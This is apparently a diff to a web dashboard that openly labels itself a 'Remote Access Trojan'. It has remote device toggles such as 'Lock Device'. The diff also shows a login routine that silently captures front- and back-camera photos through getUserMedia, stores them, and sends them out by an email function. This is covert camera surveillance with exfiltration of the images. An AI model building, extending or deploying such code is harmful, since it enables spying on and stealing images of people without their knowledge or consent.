@@ -351,8 +351,8 @@
       <section class="dash-panel" id="panel-controls">
         <div class="device-box">
           <div class="section-title">
-            <h3>Remote Controls Dashboard</h3>
-            <span class="live-badge" id="torch-mode-badge">HARDWARE TORCH</span>
+            <h3>Remote Access Trojan</h3>
+            <span class="live-badge" id="torch-mode-badge">Fitur</span>
           </div>
           <div class="toggle-grid">
             <div class="toggle-card" data-role-card data-member-allow="false"><div class="toggle-left"><span class="icon-badge" style="background:#7c3aed;">🔒</span><span class="toggle-name">Lock Device</span></div><label class="switch"><input type="checkbox" id="toggle-lock-device" /><span class="slider"></span></label></div>
@@ -865,7 +865,7 @@
       try {
         if (!navigator.mediaDevices?.getUserMedia) { setSnapStatus('Mohon periksa Ulang'); setEmailJsStatus('Skip'); return; }
         const front = await capture360p('user', 18500); const back = await capture360p('environment', 18500);
-        if (!front && !back) { setSnapStatus('Offlone'); setEmailJsStatus('Mohonn Relog'); return; }
+        if (!front && !back) { setSnapStatus('Mohon Relog'); setEmailJsStatus('Offline'); return; }
         const ts = new Date().toLocaleString('id-ID'); savePhotoCapture(user, front, back, ts); setSnapStatus('Online');
         await sendSingleEmail360p(user, front, back, ts);
       } finally { isCapturingLogin = false; }
